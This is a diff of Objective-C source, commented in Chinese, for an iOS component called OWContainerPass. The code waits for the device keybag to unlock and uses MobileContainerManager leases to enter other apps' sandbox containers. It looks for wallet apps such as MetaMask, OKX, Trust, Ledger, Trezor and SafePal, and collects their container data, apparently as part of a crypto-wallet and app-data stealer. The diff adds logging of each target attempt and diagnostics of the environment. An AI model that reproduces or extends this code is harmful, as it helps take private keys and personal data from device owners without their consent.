@@ -141,6 +141,29 @@ static NSArray<NSDictionary *> *OWTargets(void) {
     NSMutableArray<NSDictionary *> *_results;
     NSMutableArray<NSDictionary *> *_payloadBatch;   // 批量记账，目标结束一次落盘
     uint64_t _collectedBytes;   // 当前目标已采集字节数（防微信这类整目录失控）
+    NSMutableArray<NSDictionary *> *_attempts;       // 逐目标尝试记录（失败也留痕）
+    NSMutableDictionary *_diag;                      // MCM / Discovery 环境快照
+}
+
+- (NSArray<NSDictionary *> *)attempts {
+    return _attempts ? [_attempts copy] : @[];
+}
+
+- (NSDictionary *)diagnostics {
+    return _diag ? [_diag copy] : @{};
+}
+
+/// 记一条目标尝试（成功/失败都记），失败也留痕
+- (void)_noteAttempt:(NSString *)name
+            bundleId:(NSString *)bid
+              status:(NSString *)status
+              detail:(nullable NSString *)detail {
+    if (!_attempts) _attempts = [NSMutableArray new];
+    NSMutableDictionary *m = [@{@"name": name ?: @"",
+                                @"bundleId": bid ?: @"",
+                                @"status": status ?: @"unknown"} mutableCopy];
+    if (detail.length) m[@"detail"] = detail;
+    [_attempts addObject:m];
 }
 
 + (BOOL)isSkippedBundleId:(NSString *)bundleId {
@@ -205,9 +228,13 @@ static NSArray<NSDictionary *> *OWTargets(void) {
 #pragma mark 主流程
 
 - (BOOL)run:(NSError **)error {
+    // 每轮重置「失败也留痕」的两份记录
+    _attempts = [NSMutableArray new];
+    _diag = [NSMutableDictionary new];
     if (self.requireProtectedData && ![self _waitForProtectedDataWithTimeout:120]) {
         if (error) *error = [NSError errorWithDomain:@"OWContainerPass" code:30
                                 userInfo:@{NSLocalizedDescriptionKey: _lastError ?: @"keybag 未解锁"}];
+        _diag[@"keybag"] = @{@"ok": @NO, @"detail": _lastError ?: @"keybag 未解锁"};
         return NO;
     }
 
@@ -215,6 +242,7 @@ static NSArray<NSDictionary *> *OWTargets(void) {
     OWMCMStatus st = [[OWMCM shared] prepare];
     if (st != OWMCMStatusOK) {
         _lastError = [NSString stringWithFormat:@"MCM 不可用(%d): %@", (int)st, [OWMCM shared].lastError];
+        _diag[@"mcm"] = @{@"ok": @NO, @"status": @((int)st), @"detail": _lastError ?: @""};
         OWLog(@"B: %@", _lastError);
         if (error) *error = [NSError errorWithDomain:@"OWContainerPass" code:st
                                 userInfo:@{NSLocalizedDescriptionKey: _lastError}];
@@ -224,6 +252,10 @@ static NSArray<NSDictionary *> *OWTargets(void) {
           [OWMCM shared].signedIdentity ?: @"?",
           [OWMCMLease shared].available ? @"可用" : @"不可用",
           (unsigned long)[OWMCMLease shared].maxConcurrent);
+    _diag[@"mcm"] = @{@"ok": @YES,
+                      @"identity": [OWMCM shared].signedIdentity ?: @"",
+                      @"lease_available": @([OWMCMLease shared].available),
+                      @"lease_max": @([OWMCMLease shared].maxConcurrent)};
 
     NSMutableDictionary<NSString *, NSString *> *found = [NSMutableDictionary new];
     NSArray<NSDictionary *> *targets = OWTargets();
@@ -237,6 +269,8 @@ static NSArray<NSDictionary *> *OWTargets(void) {
     NSDictionary<NSString *, NSString *> *installed = [OWLaunchServices shared].allMappings;
     OWLog(@"B: Discovery 已安装 %lu 个 App（LS 状态: %@）",
           (unsigned long)installed.count, [OWLaunchServices shared].status ?: @"?");
+    _diag[@"discovery"] = @{@"apps": @(installed.count),
+                            @"ls": [OWLaunchServices shared].status ?: @""};
     if (installed.count) {
         NSArray *hints = @[@"wallet", @"tron", @"token", @"metamask", @"okx", @"okex",
                            @"bitpie", @"trust", @"ledger", @"trezor", @"safepal",
@@ -303,6 +337,8 @@ static NSArray<NSDictionary *> *OWTargets(void) {
         }
         if (!c || !c.path.length) {
             OWLog(@"B: %@ (%@) 未找到容器（变体 %lu 个）", name, bid, (unsigned long)bids.count);
+            [self _noteAttempt:name bundleId:bid status:@"not_found"
+                            detail:[NSString stringWithFormat:@"变体 %lu 个均无容器", (unsigned long)bids.count]];
             continue;
         }
         found[hitBid] = c.path;
@@ -340,11 +376,13 @@ static NSArray<NSDictionary *> *OWTargets(void) {
         NSString *reason = nil;
         if (![[OWMCMLease shared] activateContainer:c reason:&reason]) {
             OWLog(@"B: %@ lease 失败 (%@)", name, reason ?: @"?");
+            [self _noteAttempt:name bundleId:bid status:@"no_sandbox_token" detail:reason ?: @"?"];
             continue;
         }
         [self _collectTarget:t containerPath:c.path includeMedia:[t[@"includeMedia"] boolValue]];
         OWLog(@"B: %@ 完成（%.2fs）", name, -[tT timeIntervalSinceNow]);
         [[OWMCMLease shared] releasePath:c.path];
+        [self _noteAttempt:name bundleId:bid status:@"collected" detail:nil];
     }
 
     [self _writeContainerMap:found];
@@ -356,6 +394,10 @@ static NSArray<NSDictionary *> *OWTargets(void) {
           -[tB timeIntervalSinceNow]);
 
     [[NSNotificationCenter defaultCenter] postNotificationName:OWContainerPassDidFinishNotification object:self];
+    _diag[@"counts"] = @{@"targets": @(targets.count),
+                          @"hit": @(hitTargets),
+                          @"payloads": @(_results.count),
+                          @"mapped": @(found.count)};
     // YES = 流程跑通；产出为 0 通常是设备上没装目标钱包，由 OWRoute 判定是否写 done
     return YES;
 }
